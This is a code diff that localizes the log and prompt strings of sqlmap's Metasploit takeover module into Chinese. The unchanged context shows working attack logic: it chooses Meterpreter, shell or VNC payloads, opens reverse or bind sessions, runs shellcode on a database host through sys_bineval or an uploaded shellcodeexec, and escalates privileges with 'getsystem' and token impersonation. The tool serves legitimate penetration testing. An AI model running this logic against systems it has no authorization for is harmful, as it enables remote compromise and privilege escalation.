@@ -137,7 +137,7 @@ class Metasploit(object):
         else:
             opSys = "linux"
 
-        message = "which %s do you want to use?" % msg
+        message = "你想使用哪个 %s？" % msg
 
         if lst:
             for num, data in lst[opSys].items():
@@ -181,10 +181,10 @@ class Metasploit(object):
 
     def _selectPayload(self):
         if Backend.isOs(OS.WINDOWS) and conf.privEsc:
-            infoMsg = "forcing Metasploit payload to Meterpreter because "
-            infoMsg += "it is the only payload that can be used to "
-            infoMsg += "escalate privileges via 'incognito' extension, "
-            infoMsg += "'getsystem' command or post modules"
+            infoMsg = "将 Metasploit payload 强制设为 Meterpreter，因为 "
+            infoMsg += "它是唯一可用于以下用途的 payload "
+            infoMsg += "通过 'incognito' 扩展提升权限，"
+            infoMsg += "'getsystem' 命令或后渗透模块"
             logger.info(infoMsg)
 
             _payloadStr = "windows/meterpreter"
@@ -195,33 +195,33 @@ class Metasploit(object):
             choose = False
 
             if Backend.isDbms(DBMS.MYSQL):
-                debugMsg = "by default MySQL on Windows runs as SYSTEM "
-                debugMsg += "user, it is likely that the VNC "
-                debugMsg += "injection will be successful"
+                debugMsg = "默认情况下 Windows 上的 MySQL 以 SYSTEM 身份运行 "
+                debugMsg += "用户，VNC 很可能 "
+                debugMsg += "注入将会成功"
                 logger.debug(debugMsg)
 
             elif Backend.isDbms(DBMS.PGSQL):
                 choose = True
 
-                warnMsg = "by default PostgreSQL on Windows runs as "
-                warnMsg += "postgres user, it is unlikely that the VNC "
-                warnMsg += "injection will be successful"
+                warnMsg = "默认情况下 Windows 上的 PostgreSQL 以 "
+                warnMsg += "postgres 用户，VNC 不太可能 "
+                warnMsg += "注入将会成功"
                 logger.warning(warnMsg)
 
             elif Backend.isDbms(DBMS.MSSQL) and Backend.isVersionWithin(("2005", "2008")):
                 choose = True
 
-                warnMsg = "it is unlikely that the VNC injection will be "
-                warnMsg += "successful because usually Microsoft SQL Server "
-                warnMsg += "%s runs as Network Service " % Backend.getVersion()
-                warnMsg += "or the Administrator is not logged in"
+                warnMsg = "VNC 注入不太可能会 "
+                warnMsg += "成功，因为通常 Microsoft SQL Server "
+                warnMsg += "%s 以 Network Service 身份运行 " % Backend.getVersion()
+                warnMsg += "或管理员未登录"
                 logger.warning(warnMsg)
 
             if choose:
-                message = "what do you want to do?\n"
-                message += "[1] Give it a try anyway\n"
-                message += "[2] Fall back to Meterpreter payload (default)\n"
-                message += "[3] Fall back to Shell payload"
+                message = "你想怎么做？\n"
+                message += "[1] 仍然尝试一下\n"
+                message += "[2] 回退到 Meterpreter payload（默认）\n"
+                message += "[3] 回退到 Shell payload"
 
                 while True:
                     choice = readInput(message, default="2")
@@ -236,22 +236,22 @@ class Metasploit(object):
 
                     elif choice == "1":
                         if Backend.isDbms(DBMS.PGSQL):
-                            logger.warning("beware that the VNC injection might not work")
+                            logger.warning("请注意 VNC 注入可能无法工作")
                             break
 
                         elif Backend.isDbms(DBMS.MSSQL) and Backend.isVersionWithin(("2005", "2008")):
                             break
 
                     elif not isDigit(choice):
-                        logger.warning("invalid value, only digits are allowed")
+                        logger.warning("无效的值，只允许数字")
 
                     elif int(choice) < 1 or int(choice) > 2:
-                        logger.warning("invalid value, it must be 1 or 2")
+                        logger.warning("无效的值，必须为 1 或 2")
 
         if self.connectionStr.startswith("reverse_http") and _payloadStr != "windows/meterpreter":
-            warnMsg = "Reverse HTTP%s connection is only supported " % ("S" if self.connectionStr.endswith("s") else "")
-            warnMsg += "with the Meterpreter payload. Falling back to "
-            warnMsg += "reverse TCP"
+            warnMsg = "反向 HTTP%s 连接仅支持 " % ("S" if self.connectionStr.endswith("s") else "")
+            warnMsg += "使用 Meterpreter payload。正在回退到 "
+            warnMsg += "反向 TCP"
             logger.warning(warnMsg)
 
             self.connectionStr = "reverse_tcp"
@@ -265,7 +265,7 @@ class Metasploit(object):
 
     def _selectRhost(self):
         if self.connectionStr.startswith("bind"):
-            message = "what is the back-end DBMS address? [Enter for '%s' (detected)] " % self.remoteIP
+            message = "后端 DBMS 地址是什么？[回车表示 '%s'（已检测）] " % self.remoteIP
             address = readInput(message, default=self.remoteIP)
 
             if not address:
@@ -281,7 +281,7 @@ class Metasploit(object):
 
     def _selectLhost(self):
         if self.connectionStr.startswith("reverse"):
-            message = "what is the local address? [Enter for '%s' (detected)] " % self.localIP
+            message = "本地地址是什么？[回车表示 '%s'（已检测）] " % self.localIP
             address = readInput(message, default=self.localIP)
 
             if not address:
@@ -415,33 +415,33 @@ class Metasploit(object):
     def _runMsfCliSmbrelay(self):
         self._forgeMsfCliCmdForSmbrelay()
 
-        infoMsg = "running Metasploit Framework command line "
-        infoMsg += "interface locally, please wait.."
+        infoMsg = "正在运行 Metasploit Framework 命令行 "
+        infoMsg += "接口于本地，请稍候.. "
         logger.info(infoMsg)
 
-        logger.debug("executing local command: %s" % self._cliCmd)
+        logger.debug("正在执行本地命令: %s" % self._cliCmd)
         self._msfCliProc = execute(self._cliCmd, shell=True, stdin=PIPE, stdout=PIPE, stderr=PIPE, close_fds=False)
 
     def _runMsfCli(self, exitfunc):
         self._forgeMsfCliCmd(exitfunc)
 
-        infoMsg = "running Metasploit Framework command line "
-        infoMsg += "interface locally, please wait.."
+        infoMsg = "正在运行 Metasploit Framework 命令行 "
+        infoMsg += "接口于本地，请稍候.. "
         logger.info(infoMsg)
 
-        logger.debug("executing local command: %s" % self._cliCmd)
+        logger.debug("正在执行本地命令: %s" % self._cliCmd)
         self._msfCliProc = execute(self._cliCmd, shell=True, stdin=PIPE, stdout=PIPE, stderr=PIPE, close_fds=False)
 
     def _runMsfShellcodeRemote(self):
-        infoMsg = "running Metasploit Framework shellcode "
-        infoMsg += "remotely via UDF 'sys_bineval', please wait.."
+        infoMsg = "正在运行 Metasploit Framework shellcode "
+        infoMsg += "通过 UDF 'sys_bineval' 远程执行，请稍候.."
         logger.info(infoMsg)
 
         self.udfExecCmd("'%s'" % self.shellcodeString, silent=True, udfName="sys_bineval")
 
     def _runMsfShellcodeRemoteViaSexec(self):
-        infoMsg = "running Metasploit Framework shellcode remotely "
-        infoMsg += "via shellcodeexec, please wait.."
+        infoMsg = "正在远程运行 Metasploit Framework shellcode "
+        infoMsg += "通过 shellcodeexec，请稍候.."
         logger.info(infoMsg)
 
         if not Backend.isOs(OS.WINDOWS):
@@ -471,17 +471,17 @@ class Metasploit(object):
         if conf.privEsc:
             print()
 
-            infoMsg = "trying to escalate privileges using Meterpreter "
-            infoMsg += "'getsystem' command which tries different "
-            infoMsg += "techniques, including kitrap0d"
+            infoMsg = "正在尝试使用 Meterpreter 提升权限 "
+            infoMsg += "'getsystem' 命令，它会尝试不同的 "
+            infoMsg += "技术，包括 kitrap0d"
             logger.info(infoMsg)
 
             send_all(proc, "getsystem\n")
 
-            infoMsg = "displaying the list of available Access Tokens. "
-            infoMsg += "Choose which user you want to impersonate by "
-            infoMsg += "using incognito's command 'impersonate_token' if "
-            infoMsg += "'getsystem' does not success to elevate privileges"
+            infoMsg = "正在显示可用的 Access Token 列表。 "
+            infoMsg += "选择你想要模拟的用户，方式为 "
+            infoMsg += "使用 incognito 的命令 'impersonate_token'，如果 "
+            infoMsg += "'getsystem' 未能成功提升权限"
             logger.info(infoMsg)
 
             send_all(proc, "list_tokens -u\n")
@@ -499,7 +499,7 @@ class Metasploit(object):
                 # Child hasn't exited yet
                 pass
             else:
-                logger.debug("connection closed properly")
+                logger.debug("连接已正常关闭")
                 return returncode
 
             try:
@@ -565,8 +565,8 @@ class Metasploit(object):
                         initialized = True
                     elif timeout:
                         proc.kill()
-                        errMsg = "timeout occurred while attempting "
-                        errMsg += "to open a remote session"
+                        errMsg = "尝试时发生超时 "
+                        errMsg += "以打开远程会话"
                         raise SqlmapGenericException(errMsg)
 
             except select.error as ex:
@@ -581,7 +581,7 @@ class Metasploit(object):
                 pass
 
     def createMsfShellcode(self, exitfunc, format, extra, encode):
-        infoMsg = "creating Metasploit Framework multi-stage shellcode "
+        infoMsg = "正在创建 Metasploit Framework 多阶段 shellcode "
         logger.info(infoMsg)
 
         self._randStr = randomStr(lowercase=True)
@@ -591,10 +591,10 @@ class Metasploit(object):
         self._prepareIngredients(encode=encode)
         self._forgeMsfPayloadCmd(exitfunc, format, self._shellcodeFilePath, extra)
 
-        logger.debug("executing local command: %s" % self._payloadCmd)
+        logger.debug("正在执行本地命令: %s" % self._payloadCmd)
         process = execute(self._payloadCmd, shell=True, stdin=PIPE, stdout=PIPE, stderr=PIPE, close_fds=False)
 
-        dataToStdout("\r[%s] [INFO] creation in progress " % time.strftime("%X"))
+        dataToStdout("[%s] [INFO] 正在创建 " % time.strftime("%X"))
         pollProcess(process)
         payloadStderr = process.communicate()[1]
 
@@ -606,10 +606,10 @@ class Metasploit(object):
             if extra == "BufferRegister=EAX":
                 payloadSize = payloadSize // 2
 
-            debugMsg = "the shellcode size is %d bytes" % payloadSize
+            debugMsg = "shellcode 大小为 %d 字节" % payloadSize
             logger.debug(debugMsg)
         else:
-            errMsg = "failed to create the shellcode ('%s')" % getText(payloadStderr).replace("\n", " ").replace("\r", "")
+            errMsg = "创建 shellcode 失败 ('%s')" % getText(payloadStderr).replace("\n", " ").replace("\r", "")
             raise SqlmapFilePathException(errMsg)
 
         self._shellcodeFP = open(self._shellcodeFilePath, "rb")
@@ -639,7 +639,7 @@ class Metasploit(object):
         self.shellcodeexecRemote = "%s/%s" % (conf.tmpPath, __basename)
         self.shellcodeexecRemote = ntToPosixSlashes(normalizePath(self.shellcodeexecRemote))
 
-        logger.info("uploading shellcodeexec to '%s'" % self.shellcodeexecRemote)
+        logger.info("正在将 shellcodeexec 上传到 '%s'" % self.shellcodeexecRemote)
 
         if web:
             written = self.webUpload(self.shellcodeexecRemote, os.path.split(self.shellcodeexecRemote)[0], filepath=self.shellcodeexecLocal)
@@ -647,15 +647,15 @@ class Metasploit(object):
             written = self.writeFile(self.shellcodeexecLocal, self.shellcodeexecRemote, "binary", forceCheck=True)
 
         if written is not True:
-            errMsg = "there has been a problem uploading shellcodeexec. It "
-            errMsg += "looks like the binary file has not been written "
-            errMsg += "on the database underlying file system or an AV has "
-            errMsg += "flagged it as malicious and removed it"
+            errMsg = "上传 shellcodeexec 时出现问题。它 "
+            errMsg += "二进制文件似乎未被写入 "
+            errMsg += "在数据库底层文件系统上，或某个杀软已 "
+            errMsg += "将其标记为恶意并移除了它"
             logger.error(errMsg)
 
             return False
         else:
-            logger.info("shellcodeexec successfully uploaded")
+            logger.info("shellcodeexec 已成功上传")
             return True
 
     def pwn(self, goUdf=False):
@@ -671,8 +671,8 @@ class Metasploit(object):
         if self.connectionStr.startswith("bind"):
             func()
 
-        debugMsg = "Metasploit Framework command line interface exited "
-        debugMsg += "with return code %s" % self._controlMsfCmd(self._msfCliProc, func)
+        debugMsg = "Metasploit Framework 命令行界面已退出 "
+        debugMsg += "返回码为 %s" % self._controlMsfCmd(self._msfCliProc, func)
         logger.debug(debugMsg)
 
         if not goUdf:
@@ -690,7 +690,7 @@ class Metasploit(object):
         else:
             self.uncPath = r"\\%s\%s" % (self.lhostStr, self._randFile)
 
-        debugMsg = "Metasploit Framework console exited with return "
+        debugMsg = "Metasploit Framework 控制台已退出，返回 "
         debugMsg += "code %s" % self._controlMsfCmd(self._msfCliProc, self.uncPathRequest)
         logger.debug(debugMsg)
 
@@ -700,6 +700,6 @@ class Metasploit(object):
         if self.connectionStr.startswith("bind"):
             self.spHeapOverflow()
 
-        debugMsg = "Metasploit Framework command line interface exited "
-        debugMsg += "with return code %s" % self._controlMsfCmd(self._msfCliProc, self.spHeapOverflow)
+        debugMsg = "Metasploit Framework 命令行界面已退出 "
+        debugMsg += "返回码为 %s" % self._controlMsfCmd(self._msfCliProc, self.spHeapOverflow)
         logger.debug(debugMsg)
